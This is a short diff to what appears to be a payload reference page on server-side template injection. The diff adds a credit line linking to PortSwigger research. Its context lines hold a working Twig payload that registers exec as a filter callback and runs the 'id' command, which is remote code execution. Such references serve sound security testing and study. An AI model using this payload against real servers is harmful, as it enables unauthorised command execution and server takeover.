@@ -59,3 +59,5 @@ public function registerUndefinedFilterCallback($callable)
 {{_self.env.registerUndefinedFilterCallback("exec")}}
 {{_self.env.getFilter("id")}}
 ```
+
+> This page was compiled by the help of James Kettle's research at https://portswigger.net/blog/server-side-template-injection
